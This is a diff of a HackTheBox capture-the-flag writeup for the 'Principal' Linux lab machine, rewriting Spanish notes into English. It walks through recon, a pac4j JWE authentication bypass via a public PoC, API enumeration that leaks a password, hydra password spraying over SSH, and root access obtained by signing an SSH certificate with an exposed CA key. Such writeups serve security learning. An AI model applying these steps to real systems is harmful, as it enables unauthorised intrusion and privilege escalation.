@@ -1,5 +1,8 @@
 ---
-hidden: true
+description: >-
+  Principal HackTheBox Medium Linux machine writeup covering a pac4j JWE
+  authentication bypass, API enumeration, SSH credential reuse, and SSH CA
+  privilege escalation.
 icon: linux
 ---
 
@@ -8,18 +11,23 @@ icon: linux
 {% embed url="https://app.hackthebox.com/machines/principal" %}
 
 {% hint style="warning" %}
-**ySkills:**
+**Skills:**
 
-*
+* Port scanning and web application enumeration
+* pac4j JWE authentication bypass (CVE-2026-29000)
+* Authenticated API enumeration and credential reuse
+* SSH certificate authority privilege escalation
 {% endhint %}
 
 ## Reconnaissance
 
-espace de travail
+### Workspace setup
 
 <figure><img src="../../../.gitbook/assets/image (1743).png" alt=""><figcaption></figcaption></figure>
 
-scan nmap
+### Port scanning
+
+Start with a full TCP scan to identify exposed services:
 
 {% code overflow="wrap" %}
 ```bash
@@ -27,11 +35,11 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.129.244.220 -oG allPorts
 ```
 {% endcode %}
 
-puerto 22 y 8080
+The scan identifies SSH on port `22` and HTTP on port `8080`.
 
 <figure><img src="../../../.gitbook/assets/image (1744).png" alt=""><figcaption></figcaption></figure>
 
-scan puerto nmap
+Perform a targeted service and version scan:
 
 {% code overflow="wrap" %}
 ```bash
@@ -41,33 +49,37 @@ nmap -sCV -p22,8080 10.129.244.220 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (1745).png" alt=""><figcaption></figcaption></figure>
 
-puerto 8080&#x20;
+### Web application analysis
+
+The web application listens on port `8080`.
 
 <figure><img src="../../../.gitbook/assets/image (1746).png" alt=""><figcaption></figcaption></figure>
 
-vemos que tiene pac4j de version 1.2.0
+The application uses pac4j `1.2.0`.
 
 <figure><img src="../../../.gitbook/assets/image (1757).png" alt=""><figcaption></figcaption></figure>
 
-vemos que esta version es vuon a Authentication Bypass via JWE-Wrapped PlainJWT con esta CVE CVE-2026-29000
+### Authentication bypass
+
+This pac4j version is vulnerable to an authentication bypass using a JWE-wrapped PlainJWT. The issue is tracked as `CVE-2026-29000`.
 
 {% embed url="https://github.com/advisories/GHSA-pm7g-w2cf-q238" %}
 
 <figure><img src="../../../.gitbook/assets/image (1758).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer fuzzing&#x20;
+Enumerate application paths with Gobuster:
 
 {% code overflow="wrap" %}
 ```bash
-gobuster dir -w `fzf-wordlists` -u http://10.129.244.220:8080/ -t 100     
+gobuster dir -w `fzf-wordlists` -u http://10.129.244.220:8080/ -t 100
 ```
 {% endcode %}
 
-y vemos que hay la pagina dashboard que nos podemos conectar sin cookie
+The dashboard redirects unauthenticated users to the login page.
 
 <figure><img src="../../../.gitbook/assets/image (1759).png" alt=""><figcaption></figcaption></figure>
 
-si nos conectamos por detras se envia un  GET a api/auth/jwks que nos genra una public key&#x20;
+Loading the dashboard triggers a request to `/api/auth/jwks`, which exposes the public JSON Web Key Set:
 
 {% code overflow="wrap" %}
 ```json
@@ -86,15 +98,15 @@ si nos conectamos por detras se envia un  GET a api/auth/jwks que nos genra una 
 
 <figure><img src="../../../.gitbook/assets/image (1760).png" alt=""><figcaption></figcaption></figure>
 
-vamos a usar esta public key para hacer un jwt valido&#x20;
+Use the exposed public key to generate a valid administrator token.
 
 {% embed url="https://codeant.ai/security-research/pac4j-jwt-authentication-bypass-public-key" %}
 
-y vamos a usar este poc
+Use the following proof of concept:
 
 {% embed url="https://github.com/alihussainzada/CVE-2026-29000-Python-PoC-pac4j-JWT-AuthenticationBypass-Poc" %}
 
-y lo executamos&#x20;
+Run the proof of concept with the `admin` username and `ROLE_ADMIN` role:
 
 {% code overflow="wrap" %}
 ```bash
@@ -105,7 +117,7 @@ python3 poc.py \
 ```
 {% endcode %}
 
-y me jenera este api token&#x20;
+The proof of concept returns an administrator bearer token. Store it in a variable before making authenticated requests:
 
 {% code overflow="wrap" %}
 ```bash
@@ -115,7 +127,9 @@ Authorization: Bearer eyJhbGciOiAiUlNBLU9BRVAtMjU2IiwgImVuYyI6ICJBMTI4R0NNIiwgIm
 
 <figure><img src="../../../.gitbook/assets/image (1761).png" alt=""><figcaption></figcaption></figure>
 
-en el fichero /static/js/app.js podemos ver las rutas expuertas de la api&#x20;
+### Authenticated API enumeration
+
+Review `static/js/app.js` to identify the exposed API routes:
 
 {% code overflow="wrap" %}
 ```bash
@@ -130,7 +144,7 @@ const SETTINGS_ENDPOINT = '/api/settings';
 
 <figure><img src="../../../.gitbook/assets/image (1762).png" alt=""><figcaption></figcaption></figure>
 
-si enumeramos los users&#x20;
+Use the administrator token to enumerate users. The captured request below calls `/api/users`.
 
 {% code overflow="wrap" %}
 ```http
@@ -140,7 +154,7 @@ curl --path-as-is -i -s -k -X $'GET' \
 ```
 {% endcode %}
 
-podemos enuemerar usuarios&#x20;
+The response lists eight users. The `svc-deploy` account is especially relevant because it handles automated SSH certificate deployments.
 
 <figure><img src="../../../.gitbook/assets/image (1763).png" alt=""><figcaption></figcaption></figure>
 
@@ -161,7 +175,7 @@ echo '{"users":[{"email":"s.chen@principal-corp.local","username":"admin","note"
 
 <figure><img src="../../../.gitbook/assets/image (1764).png" alt=""><figcaption></figcaption></figure>
 
-y aqui podemos enumerar las settings&#x20;
+Next, request the application settings through `/api/settings`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -173,7 +187,7 @@ curl --path-as-is -i -s -k -X $'GET' \
 
 <figure><img src="../../../.gitbook/assets/image (1765).png" alt=""><figcaption></figcaption></figure>
 
-y lo convertimos a jq
+Format the JSON response with `jq` to review the configuration:
 
 {% code overflow="wrap" %}
 ```bash
@@ -181,13 +195,15 @@ echo '{"system":{"applicationName":"Principal Internal Platform","javaVersion":"
 ```
 {% endcode %}
 
-y vemos una contra en encryption key
+The `encryptionKey` value exposes a reusable password:
 
 * D3pl0y\_\$$H\_Now42!
 
 <figure><img src="../../../.gitbook/assets/image (1766).png" alt=""><figcaption></figcaption></figure>
 
-y hacmeos brute force
+### SSH access
+
+Test the leaked password against the usernames gathered from the API:
 
 {% code overflow="wrap" %}
 ```bash
@@ -195,17 +211,17 @@ hydra -L users.txt -p 'D3pl0y_$$H_Now42!' ssh://10.129.244.220
 ```
 {% endcode %}
 
-y m e encutra que el usuario svc deploy tiene esta contraseña&#x20;
+The password is valid for the `svc-deploy` account.
 
 <figure><img src="../../../.gitbook/assets/image (1767).png" alt=""><figcaption></figcaption></figure>
 
-cat user.txt
+Connect as `svc-deploy` and retrieve the user flag:
 
 <figure><img src="../../../.gitbook/assets/image (1768).png" alt=""><figcaption></figcaption></figure>
 
-### Privilege esclaation
+### Privilege escalation
 
-vemos que nuestro usaurio aparitene a deployers
+The `svc-deploy` account belongs to the `deployers` group.
 
 {% code overflow="wrap" %}
 ```bash
@@ -215,7 +231,7 @@ id
 
 <figure><img src="../../../.gitbook/assets/image (1769).png" alt=""><figcaption></figcaption></figure>
 
-vamos a buscar que puede hacer esto grupo&#x20;
+Enumerate files accessible to this group:
 
 {% code overflow="wrap" %}
 ```bash
@@ -223,7 +239,7 @@ find / -group deployers 2>/dev/null
 ```
 {% endcode %}
 
-tienes accepo a todo esto&#x20;
+The group can access the SSH certificate authority material:
 
 > /etc/ssh/sshd\_config.d/60-principal.conf\
 > /opt/principal/ssh\
@@ -232,7 +248,7 @@ tienes accepo a todo esto&#x20;
 
 <figure><img src="../../../.gitbook/assets/image (1770).png" alt=""><figcaption></figcaption></figure>
 
-si leemos esta config /etc/ssh/sshd\_config.d/60-principal.conf pone lo siguiente&#x20;
+Inspect `/etc/ssh/sshd_config.d/60-principal.conf`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -244,12 +260,13 @@ TrustedUserCAKeys /opt/principal/ssh/ca.pub
 ```
 {% endcode %}
 
-y vemos que rootse puede contar solo con key y tenemos la key ca.pub
+`PermitRootLogin prohibit-password` permits root authentication with a key. The accessible CA private key can sign a certificate for the `root` principal.
 
 <figure><img src="../../../.gitbook/assets/image (1771).png" alt=""><figcaption></figcaption></figure>
 
-vamos a crear una llave para **Generate a Temporary Keypair:**\
-The user generates a standard SSH keypair on their local or target machine:
+### Abuse the SSH certificate authority
+
+Generate a temporary key pair:
 
 {% code overflow="wrap" %}
 ```bash
@@ -257,10 +274,9 @@ ssh-keygen -t rsa -b 4096 -f /tmp/id_rsa -N ""
 ```
 {% endcode %}
 
-vamos a firmar como si fuera para el usuario root
+Sign the public key for the `root` principal with the exposed CA private key:
 
-Sign the Key for Root Access:\
-Using the exposed CA private key, a certificate is generated. The -I flag defines the key identity, the -n flag specifies the valid principals (usernames), and the execution signs the public key:bash
+`-I` sets the certificate identity. `-n` sets the valid principal.
 
 {% code overflow="wrap" %}
 ```bash
@@ -270,7 +286,7 @@ ssh-keygen -s /opt/principal/ssh/ca -I "Exploit" -n root /tmp/id_rsa.pub
 
 <figure><img src="../../../.gitbook/assets/image (1772).png" alt=""><figcaption></figcaption></figure>
 
-y me conecto como root
+Connect locally as `root` with the signed certificate:
 
 {% code overflow="wrap" %}
 ```bash
@@ -282,6 +298,6 @@ whoami
 
 <figure><img src="../../../.gitbook/assets/image (1773).png" alt=""><figcaption></figcaption></figure>
 
-flag root.txt
+Retrieve the root flag:
 
 <figure><img src="../../../.gitbook/assets/image (1774).png" alt=""><figcaption></figcaption></figure>
